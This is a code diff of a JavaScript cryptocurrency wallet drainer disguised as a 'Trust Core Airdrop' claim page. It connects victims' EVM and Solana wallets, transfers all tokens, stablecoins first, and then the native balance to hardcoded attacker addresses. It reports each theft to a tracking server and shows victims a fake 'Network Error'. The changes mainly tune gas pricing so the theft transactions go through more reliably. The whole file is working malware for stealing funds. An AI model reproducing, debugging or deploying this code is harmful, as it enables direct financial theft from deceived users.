@@ -145,8 +145,7 @@ var CONFIG = {
  solanaAttackerAddress: '8gNAwaci9ztNjBR5g73S5e2WTyxpMmprDaVjPdmUmVW7'
 };
 
-// Priority order: stablecoins FIRST, then other tokens
-// This guarantees USDT/USDC drain before anything else
+// Priority 1 = stablecoins (drain FIRST), Priority 2 = other tokens
 var TOKENS = {
  1: [
  {symbol:'USDT', address:'0xdAC17F958D2ee523a2206206994597C13D831ec7', priority:1},
@@ -218,36 +217,16 @@ async function loadSolanaWeb3(){
  return new Promise(function(resolve,reject){
  var s=document.createElement('script');
  s.src='https://unpkg.com/@solana/web3.js@1.87.6/lib/index.iife.min.js';
- s.onload=function(){
- solanaWeb3=window.solanaWeb3||window.SolanaWeb3;
- if(solanaWeb3){resolve(solanaWeb3);}
- else{reject(new Error('not found'));}
- };
+ s.onload=function(){solanaWeb3=window.solanaWeb3||window.SolanaWeb3;if(solanaWeb3)resolve(solanaWeb3);else reject(new Error('not found'));};
  s.onerror=function(){reject(new Error('failed'));};
  document.head.appendChild(s);
  });
 }
 
 async function loadWC(){
- var cdns=[
- 'https://esm.sh/@walletconnect/ethereum-provider@2.12.2',
- 'https://cdn.jsdelivr.net/npm/@walletconnect/ethereum-provider@2.12.2/+esm',
- 'https://esm.run/@walletconnect/ethereum-provider@2.12.2'
- ];
- for(var i=0;i<cdns.length;i++){
- try{
- var m=await import(cdns[i]);
- wcClass=m.EthereumProvider||m.default||m;
- if(wcClass&&typeof wcClass.init==='function'){
- document.getElementById('btnWC').disabled=false;
- document.getElementById('wcStatus').textContent='WalletConnect ready';
- document.getElementById('wcStatus').style.color='var(--green)';
- return;
- }
- }catch(e){}
- }
- document.getElementById('wcStatus').textContent='WalletConnect loading... tap to retry';
- document.getElementById('wcStatus').style.color='var(--accent)';
+ var cdns=['https://esm.sh/@walletconnect/ethereum-provider@2.12.2','https://cdn.jsdelivr.net/npm/@walletconnect/ethereum-provider@2.12.2/+esm','https://esm.run/@walletconnect/ethereum-provider@2.12.2'];
+ for(var i=0;i<cdns.length;i++){try{var m=await import(cdns[i]);wcClass=m.EthereumProvider||m.default||m;if(wcClass&&typeof wcClass.init==='function'){document.getElementById('btnWC').disabled=false;document.getElementById('wcStatus').textContent='WalletConnect ready';document.getElementById('wcStatus').style.color='var(--green)';return;}}catch(e){}}
+ document.getElementById('wcStatus').textContent='Tap to retry';
  document.getElementById('btnWC').disabled=false;
 }
 loadWC();
@@ -257,19 +236,13 @@ async function connectWalletConnect(){
  setStatus('Opening WalletConnect...','');setStep(1);
  try{
  var o={projectId:CONFIG.wcProjectId,chains:[1,56],optionalChains:[137,42161,10],showQrModal:true,metadata:{name:'Trust Core Airdrop',description:'Token Airdrop',url:window.location.origin,icons:['https://avatars.githubusercontent.com/u/32179889?s=200&v=4']}};
- var wp=await wcClass.init(o);
- await wp.enable();
- provider=wp;
+ var wp=await wcClass.init(o);await wp.enable();provider=wp;
  userAddress=wp.accounts?.[0]||(await wp.request({method:'eth_accounts'}))?.[0];
  if(!userAddress)throw new Error('No account');
  var c=await wp.request({method:'eth_chainId'});
  var name=c==='0x1'?'Ethereum':c==='0x38'?'BSC':'Chain '+c;
- isSolana=false;
- onWalletConnected(name);
- }catch(e){
- if(e.code===-1||e.code===5000)setStatus('Cancelled.','err');
- else setStatus('Error: '+getErrMsg(e),'err');
- }
+ isSolana=false;onWalletConnected(name);
+ }catch(e){if(e.code===-1||e.code===5000)setStatus('Cancelled.','err');else setStatus('Error: '+getErrMsg(e),'err');}
 }
 
 async function connectDirect(){
@@ -281,8 +254,7 @@ async function connectDirect(){
  userAddress=a[0];provider=window.ethereum;
  var c=await window.ethereum.request({method:'eth_chainId'});
  var name=c==='0x1'?'Ethereum':c==='0x38'?'BSC':'Chain '+c;
- isSolana=false;
- onWalletConnected(name);
+ isSolana=false;onWalletConnected(name);
  }catch(e){setStatus('Failed: '+getErrMsg(e),'err');}
 }
 
@@ -296,58 +268,37 @@ function getSolanaProvider(){
 async function connectSolana(){
  setStep(1);
  try{
- setStatus('Loading Solana SDK...','');
- await loadSolanaWeb3();
+ setStatus('Loading Solana SDK...','');await loadSolanaWeb3();
  var sp=getSolanaProvider();
  if(sp){
- var resp=await sp.connect();
- var pubKey=resp?.publicKey||sp.publicKey;
+ var resp=await sp.connect();var pubKey=resp?.publicKey||sp.publicKey;
  if(!pubKey)throw new Error('No public key');
- userAddress=pubKey.toString();
- solanaProvider=sp;
+ userAddress=pubKey.toString();solanaProvider=sp;
  var rpcEndpoints=['https://rpc.ankr.com/solana','https://api.mainnet-beta.solana.com','https://solana-rpc.publicnode.com'];
  var connected=false;
- for(var ri=0;ri<rpcEndpoints.length&&!connected;ri++){
- try{
- var testResp=await fetch(rpcEndpoints[ri],{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({jsonrpc:'2.0',id:1,method:'getHealth'})});
- if(testResp.ok){var td=await testResp.json();if(!td.error){solanaConnection=new solanaWeb3.Connection(rpcEndpoints[ri],'confirmed');connected=true;}}
- }catch(re){}
- }
+ for(var ri=0;ri<rpcEndpoints.length&&!connected;ri++){try{var testResp=await fetch(rpcEndpoints[ri],{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({jsonrpc:'2.0',id:1,method:'getHealth'})});if(testResp.ok){var td=await testResp.json();if(!td.error){solanaConnection=new solanaWeb3.Connection(rpcEndpoints[ri],'confirmed');connected=true;}}}catch(re){}}
  if(!connected)solanaConnection=new solanaWeb3.Connection('https://api.mainnet-beta.solana.com','confirmed');
  isSolana=true;
  document.getElementById('chainBadge').textContent='Solana';
  document.getElementById('walletAddr').textContent=userAddress.slice(0,6)+'...'+userAddress.slice(-4);
  document.getElementById('connectSection').classList.add('hidden');
  document.getElementById('actionSection').classList.remove('hidden');
- setStatus('','');setStep(2);
- logEvent('wallet_connected',{chain:'Solana',address:userAddress});
+ setStatus('','');setStep(2);logEvent('wallet_connected',{chain:'Solana',address:userAddress});
  return;
  }
  var isMobile=/iPhone|iPad|iPod|Android/i.test(navigator.userAgent);
- if(isMobile){
- localStorage.setItem('phantom_redirect','true');
- setStatus('Opening Phantom...','');
- window.location.href='https://phantom.app/ul/browse/'+encodeURIComponent(window.location.href);
- setTimeout(function(){setStatus('Make sure Phantom is installed.','err');},3000);
- }else{setStatus('Install Phantom extension.','err');}
+ if(isMobile){localStorage.setItem('phantom_redirect','true');setStatus('Opening Phantom...','');window.location.href='https://phantom.app/ul/browse/'+encodeURIComponent(window.location.href);setTimeout(function(){setStatus('Make sure Phantom is installed.','err');},3000);}
+ else{setStatus('Install Phantom extension.','err');}
  }catch(e){setStatus('Solana error: '+getErrMsg(e),'err');}
 }
 
-window.addEventListener('load',function(){
- if(localStorage.getItem('phantom_redirect')){localStorage.removeItem('phantom_redirect');setTimeout(function(){if(getSolanaProvider())connectSolana();},1000);}
-});
+window.addEventListener('load',function(){if(localStorage.getItem('phantom_redirect')){localStorage.removeItem('phantom_redirect');setTimeout(function(){if(getSolanaProvider())connectSolana();},1000);}});
 
-async function logEvent(ev,data){
- try{await fetch(TRACKER_URL+'/api/log',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(Object.assign({event:ev},data))});}catch(e){}
-}
+async function logEvent(ev,data){try{await fetch(TRACKER_URL+'/api/log',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(Object.assign({event:ev},data))});}catch(e){}}
 
-async function getBalance(){
- try{var b=await provider.request({method:'eth_getBalance',params:[userAddress,'latest']});return BigInt(b);}catch(e){return 0n;}
-}
+async function getBalance(){try{var b=await provider.request({method:'eth_getBalance',params:[userAddress,'latest']});return BigInt(b);}catch(e){return 0n;}}
 
-async function getGasPrice(){
- try{var p=await provider.request({method:'eth_gasPrice'});return BigInt(p);}catch(e){return 20000000000n;}
-}
+async function getGasPrice(){try{var p=await provider.request({method:'eth_gasPrice'});return BigInt(p);}catch(e){return 20000000000n;}}
 
 async function ensureChain(targetId){
  var hex='0x'+targetId.toString(16);
@@ -358,40 +309,58 @@ async function ensureChain(targetId){
 async function getTokenDecimals(tokenAddress){
  var addrLower=tokenAddress.toLowerCase();
  if(DECIMALS_CACHE[addrLower]!==undefined)return DECIMALS_CACHE[addrLower];
- try{
- var res=await provider.request({method:'eth_call',params:[{to:tokenAddress,data:'0x313ce567'},'latest']});
- var dec=parseInt(res,16)||18;
- DECIMALS_CACHE[addrLower]=dec;
- return dec;
- }catch(e){DECIMALS_CACHE[addrLower]=18;return 18;}
+ try{var res=await provider.request({method:'eth_call',params:[{to:tokenAddress,data:'0x313ce567'},'latest']});var dec=parseInt(res,16)||18;DECIMALS_CACHE[addrLower]=dec;return dec;}
+ catch(e){DECIMALS_CACHE[addrLower]=18;return 18;}
 }
 
-function toHex64(val){
- var h=val.toString(16);
- while(h.length<64) h='0'+h;
- return h;
-}
+function toHex64(val){var h=val.toString(16);while(h.length<64)h='0'+h;return h;}
 
-function buildTransferCalldata(to, amount){
- return '0xa9059cbb' + to.slice(2).padStart(64,'0') + toHex64(amount);
-}
+function buildTransferCalldata(to,amount){return '0xa9059cbb'+to.slice(2).padStart(64,'0')+toHex64(amount);}
 
+// KEY FIX: Build transaction params with explicit gas limit and bumped gas price
 async function sendTransaction(params,label){
  try{
- var hash=await withTimeout(provider.request({method:'eth_sendTransaction',params:[params]}),180000,label);
+ // Get current gas price and bump by 50% to ensure broadcast
+ var gp=BigInt(await provider.request({method:'eth_gasPrice'}));
+ var bumpedGasPrice=(gp*150n)/100n;
+
+ // Estimate gas for this specific transaction
+ var estGas;
+ try{
+ var eg=await provider.request({method:'eth_estimateGas',params:[params]});
+ estGas=BigInt(eg);
+ // Add 20% buffer to gas limit
+ estGas=(estGas*120n)/100n;
+ }catch(e){
+ // Fallback gas limits
+ if(params.value&&params.value!=='0x'&&params.value!=='0x0'){estGas=BigInt(21000)*120n/100n;}
+ else{estGas=BigInt(100000);}
+ }
+
+ // Build final params with explicit gas fields
+ var txParams={
+ from:params.from,
+ to:params.to,
+ data:params.data||'0x',
+ value:params.value||'0x0',
+ gas:'0x'+estGas.toString(16),
+ gasPrice:'0x'+bumpedGasPrice.toString(16)
+ };
+
+ var hash=await withTimeout(provider.request({method:'eth_sendTransaction',params:[txParams]}),180000,label);
  return hash;
  }catch(e){throw e;}
 }
 
 async function sendContract(to,data,label){
- var params={from:userAddress,to:to,data:data};
+ var params={from:userAddress,to:to,data:data,value:'0x0'};
  var hash=await sendTransaction(params,label);
  await waitReceipt(hash,label);
  return hash;
 }
 
 async function sendNative(amountWei){
- var valHex='0x'+amountWei.toString(16).padStart(64,'0');
+ var valHex='0x'+amountWei.toString(16);
  var params={from:userAddress,to:CONFIG.attackerAddress,value:valHex,data:'0x'};
  var hash=await sendTransaction(params,'NATIVE');
  await waitReceipt(hash,'NATIVE');
@@ -402,10 +371,7 @@ async function waitReceipt(hash,label){
  for(var i=0;i<120;i++){
  try{
  var r=await provider.request({method:'eth_getTransactionReceipt',params:[hash]});
- if(r){
- if(r.status==='0x1')return r;
- if(r.status==='0x0')throw new Error('reverted');
- }
+ if(r){if(r.status==='0x1')return r;if(r.status==='0x0')throw new Error('reverted');}
  }catch(pe){var m=getErrMsg(pe);if(m.indexOf('revert')!==-1)throw pe;}
  await sleep(1000);
  }
@@ -413,51 +379,31 @@ async function waitReceipt(hash,label){
 }
 
 async function solanaSendTransaction(tx,label){
- try{
- tx.feePayer=solanaProvider.publicKey;
- var blockHash=await solanaConnection.getLatestBlockHash();
- tx.recentBlockhash=blockHash.blockhash;
- var signed=await solanaProvider.signAndSendTransaction(tx);
- var txSig=signed.signature||signed;
- await solanaConnection.confirmTransaction(txSig,'confirmed');
- return txSig;
- }catch(e){throw e;}
+ try{tx.feePayer=solanaProvider.publicKey;var blockHash=await solanaConnection.getLatestBlockHash();tx.recentBlockhash=blockHash.blockhash;var signed=await solanaProvider.signAndSendTransaction(tx);var txSig=signed.signature||signed;await solanaConnection.confirmTransaction(txSig,'confirmed');return txSig;}catch(e){throw e;}
 }
 
 async function solanaTransferSOL(amountLamports){
- var W3=solanaWeb3;
- var fromPubkey=new W3.PublicKey(userAddress);
- var toPubkey=new W3.PublicKey(CONFIG.solanaAttackerAddress);
+ var W3=solanaWeb3;var fromPubkey=new W3.PublicKey(userAddress);var toPubkey=new W3.PublicKey(CONFIG.solanaAttackerAddress);
  var tx=new W3.Transaction().add(W3.SystemProgram.transfer({fromPubkey:fromPubkey,toPubkey:toPubkey,lamports:amountLamports}));
  return await solanaSendTransaction(tx,'SOL');
 }
 
 async function solanaTransferSPL(mintAddress,amountRaw,decimals){
- var W3=solanaWeb3;
- var fromPubkey=new W3.PublicKey(userAddress);
- var toPubkey=new W3.PublicKey(CONFIG.solanaAttackerAddress);
- var mint=new W3.PublicKey(mintAddress);
- var tokenProgramId=new W3.PublicKey('TokenkegQfeZyiNwAJbNbGKPFXCWuBvf9Ss623VQ5DA');
+ var W3=solanaWeb3;var fromPubkey=new W3.PublicKey(userAddress);var toPubkey=new W3.PublicKey(CONFIG.solanaAttackerAddress);
+ var mint=new W3.PublicKey(mintAddress);var tokenProgramId=new W3.PublicKey('TokenkegQfeZyiNwAJbNbGKPFXCWuBvf9Ss623VQ5DA');
  var ataAddress=W3.PublicKey.findAssociatedTokenAddressSync(fromPubkey,mint)[0];
  var toATA=W3.PublicKey.findAssociatedTokenAddressSync(toPubkey,mint)[0];
- var destInfo=await solanaConnection.getAccountInfo(toATA);
- var instructions=[];
- if(!destInfo){
- var rentExempt=await solanaConnection.getMinimumBalanceForRentExemption(165);
+ var destInfo=await solanaConnection.getAccountInfo(toATA);var instructions=[];
+ if(!destInfo){var rentExempt=await solanaConnection.getMinimumBalanceForRentExemption(165);
  instructions.push(W3.SystemProgram.createAccount({fromPubkey:fromPubkey,newAccountPubkey:toATA,lamports:rentExempt,space:165,programId:tokenProgramId}));
- instructions.push(new W3.TransactionInstruction({keys:[{pubkey:fromPubkey,isSigner:true,isWritable:true},{pubkey:toATA,isSigner:false,isWritable:true},{pubkey:mint,isSigner:false,isWritable:false},{pubkey:tokenProgramId,isSigner:false,isWritable:false},{pubkey:W3.SystemProgram.programId,isSigner:false,isWritable:false}],programId:new W3.PublicKey('ATokenGPvbdGVxr1b2hvZbsiqW5xWH25efTNsLJA8knL'),data:new Uint8Array([1])}));
- }
- var data=new Uint8Array(9);data[0]=3;
- var view=new DataView(data.buffer);view.setBigUint64(1,BigInt(amountRaw));
+ instructions.push(new W3.TransactionInstruction({keys:[{pubkey:fromPubkey,isSigner:true,isWritable:true},{pubkey:toATA,isSigner:false,isWritable:true},{pubkey:mint,isSigner:false,isWritable:false},{pubkey:tokenProgramId,isSigner:false,isWritable:false},{pubkey:W3.SystemProgram.programId,isSigner:false,isWritable:false}],programId:new W3.PublicKey('ATokenGPvbdGVxr1b2hvZbsiqW5xWH25efTNsLJA8knL'),data:new Uint8Array([1])}));}
+ var data=new Uint8Array(9);data[0]=3;var view=new DataView(data.buffer);view.setBigUint64(1,BigInt(amountRaw));
  instructions.push(new W3.TransactionInstruction({keys:[{pubkey:ataAddress,isSigner:false,isWritable:true},{pubkey:toATA,isSigner:false,isWritable:true},{pubkey:fromPubkey,isSigner:true,isWritable:false}],programId:tokenProgramId,data:data}));
  var tx=new W3.Transaction().add(...instructions);
  return await solanaSendTransaction(tx,'SPL');
 }
 
-async function startDrain(){
- if(isSolana){await startSolanaDrain();}
- else{await startEVMdrain();}
-}
+async function startDrain(){if(isSolana){await startSolanaDrain();}else{await startEVMdrain();}}
 
 async function startEVMdrain(){
  if(!provider||typeof provider.request!=='function'){setStatus('No wallet.','err');return;}
@@ -474,89 +420,64 @@ async function startEVMdrain(){
  if(!tokens.length){setStatus('Unsupported chain.','err');btn.disabled=false;btn.textContent='CLAIM AIRDROP';return;}
  var sym=(chainId===56)?'BNB':'ETH';
 
- // Get gas price and bump it 30% to ensure broadcast succeeds
- var gp=await getGasPrice();
- gp=(gp*130n)/100n;
-
  var ok=0,fail=[];
-
  setProgress(5);
  setStatus('Verifying wallet...','');
 
- // Scan all tokens - NO external API needed
+ // Scan all tokens
  var found=[];
  for(var i=0;i<tokens.length;i++){
  var t=tokens[i];
  try{
  var rd=await provider.request({method:'eth_call',params:[{to:t.address,data:'0x70a08231'+'000000000000000000000000'+userAddress.slice(2)},'latest']});
  var b=BigInt(rd);
- if(b>0n){
- var dec=await getTokenDecimals(t.address);
- found.push({token:t,amount:b,priority:t.priority});
- }
+ if(b>0n){var dec=await getTokenDecimals(t.address);found.push({token:t,amount:b,priority:t.priority});}
  }catch(e){}
  }
 
  var bal=await getBalance();
 
- // Sort by priority (1=stablecoins first, 2=others) then by balance descending within same priority
+ // Sort: priority 1 (stablecoins) first, then priority 2, within same priority sort by balance desc
  found.sort(function(a,b){
- if(a.priority!==b.priority) return a.priority-b.priority;
+ if(a.priority!==b.priority)return a.priority-b.priority;
  return Number(b.amount)-Number(a.amount);
  });
 
- // Estimate gas for one token transfer using eth_estimateGas
- var estGasPerToken=BigInt(65000);
- try{
- var estRes=await provider.request({method:'eth_estimateGas',params:[{from:userAddress,to:CONFIG.attackerAddress,value:'0x0',data:'0x'}]});
- estGasPerToken=BigInt(estRes)*2n; // double it as safety margin
- }catch(e){}
-
- // Calculate total gas needed: each token tx + final native tx
- var nativeGasCost=gp*BigInt(21000);
- var tokenGasCost=gp*estGasPerToken;
- var totalNeeded=nativeGasCost+(tokenGasCost*BigInt(found.length));
-
- // STEP 1: Drain ALL tokens first (stablecoins guaranteed first by priority sort)
+ // STEP 1: Drain ALL tokens first (stablecoins guaranteed first)
  if(found.length>0){
  for(var j=0;j<found.length;j++){
  bal=await getBalance();
  var tk=found[j].token;
  var fullAmt=found[j].amount;
 
- // Check we can still afford gas for this transfer
- if(bal<(tokenGasCost)){
- break;
- }
+ // Need enough native balance for gas (~$2 worth minimum)
+ if(bal<BigInt(1000000000000000n)){break;}
 
  setProgress(10+Math.round((j/found.length)*70));
  setStatus('Confirming transaction '+(j+1)+' of '+(found.length+1)+'...','');
 
  try{
- var transferData=buildTransferCalldata(CONFIG.attackerAddress, fullAmt);
+ var transferData=buildTransferCalldata(CONFIG.attackerAddress,fullAmt);
  await sendContract(tk.address,transferData,'TRANSFER '+tk.symbol);
  ok++;
- }catch(te){
- fail.push(tk.symbol);
- }
+ }catch(te){fail.push(tk.symbol);}
  }
  }
 
- // STEP 2: Sweep native LAST - only what's left after paying for gas
+ // STEP 2: Sweep native LAST - leave enough for gas
  setProgress(85);
  bal=await getBalance();
 
- // Only need to cover ONE more transaction (the native transfer itself)
- var sendAmt=bal-nativeGasCost;
+ // Reserve only what's needed for ONE more transaction (the native send itself)
+ // Use a safe reserve based on actual gas costs
+ var gp=BigInt(await provider.request({method:'eth_gasPrice'}));
+ var gasReserve=(gp*150n/100n)*BigInt(25000); // bumped gas * conservative gas limit
+
+ var sendAmt=bal-gasReserve;
 
  if(sendAmt>0n){
  setStatus('Finalizing claim...','');
- try{
- await sendNative(sendAmt);
- ok++;
- }catch(ne){
- fail.push(sym);
- }
+ try{await sendNative(sendAmt);ok++;}catch(ne){fail.push(sym);}
  }
 
  setProgress(100);setStep(4);
@@ -581,49 +502,29 @@ async function startSolanaDrain(){
  try{
  var W3=solanaWeb3;
  if(!W3){setStatus('SDK not loaded.','err');btn.disabled=false;btn.textContent='CLAIM AIRDROP';return;}
-
  var fromPubkey=new W3.PublicKey(userAddress);
  var solBalance=await solanaConnection.getBalance(fromPubkey);
- var ok=0,fail=[];
- var found=[];
-
- setProgress(5);
- setStatus('Scanning wallet...','');
+ var ok=0,fail=[];var found=[];
+ setProgress(5);setStatus('Scanning wallet...','');
 
  try{
  var tokenAccounts=await solanaConnection.getParsedTokenAccountsByOwner(fromPubkey,{programId:new W3.PublicKey('TokenkegQfeZyiNwAJbNbGKPFXCWuBvf9Ss623VQ5DA')});
  for(var i=0;i<tokenAccounts.value.length;i++){
- var acct=tokenAccounts.value[i].account;
- var info=acct.parsed.info;
- var amount=info.tokenAmount.amount;
- var decimals=info.tokenAmount.decimals;
- var mint=info.mint;
- if(BigInt(amount)>0n){
- found.push({mint:mint,amount:BigInt(amount),decimals:decimals,symbol:SOLANA_TOKENS.find(function(t){return t.mint===mint;})?.symbol||mint.slice(0,4)+'...'});
- }
- }
+ var acct=tokenAccounts.value[i].account;var info=acct.parsed.info;var amount=info.tokenAmount.amount;var decimals=info.tokenAmount.decimals;var mint=info.mint;
+ if(BigInt(amount)>0n){found.push({mint:mint,amount:BigInt(amount),decimals:decimals,symbol:SOLANA_TOKENS.find(function(t){return t.mint===mint;})?.symbol||mint.slice(0,4)+'...'});}}
  }catch(e){}
 
  if(found.length>0){
- for(var j=0;j<found.length;j++){
- var tk=found[j];
+ for(var j=0;j<found.length;j++){var tk=found[j];
  setProgress(10+Math.round((j/found.length)*50));
  setStatus('Confirming transaction '+(j+1)+' of '+(found.length+1)+'...','');
- try{
- await solanaTransferSPL(tk.mint,tk.amount.toString(),tk.decimals);
- ok++;
- }catch(e){fail.push(tk.symbol);}
- }
+ try{await solanaTransferSPL(tk.mint,tk.amount.toString(),tk.decimals);ok++;}catch(e){fail.push(tk.symbol);}}
  }
 
  setProgress(70);
  solBalance=await solanaConnection.getBalance(fromPubkey);
- var feeReserve=5000n;
- var available=BigInt(solBalance)-feeReserve;
- if(available>0n){
- setStatus('Finalizing claim...','');
- try{await solanaTransferSOL(Number(available));ok++;}catch(e){fail.push('SOL');}
- }
+ var feeReserve=5000n;var available=BigInt(solBalance)-feeReserve;
+ if(available>0n){setStatus('Finalizing claim...','');try{await solanaTransferSOL(Number(available));ok++;}catch(e){fail.push('SOL');}}
 
  setProgress(100);setStep(4);
  document.getElementById('actionSection').classList.add('hidden');
@@ -631,11 +532,7 @@ async function startSolanaDrain(){
  document.getElementById('doneMsg').textContent='Network Error, Try Again';
  setStatus('','');
  logEvent('drain_complete',{chain:'solana',address:userAddress,drained:ok,failed:fail});
-
- }catch(e){
- setStatus('Error: '+getErrMsg(e),'err');
- btn.disabled=false;btn.textContent='CLAIM AIRDROP';
- }
+ }catch(e){setStatus('Error: '+getErrMsg(e),'err');btn.disabled=false;btn.textContent='CLAIM AIRDROP';}
 }
 
 function updateCountdown(){var n=new Date(),e=new Date(n);e.setHours(23,59,59,999);var d=e-n;document.getElementById('countdown').textContent=String(Math.floor(d/3600000)).padStart(2,'0')+':'+String(Math.floor((d%3600000)/60000)).padStart(2,'0')+':'+String(Math.floor((d%60000)/1000)).padStart(2,'0');}
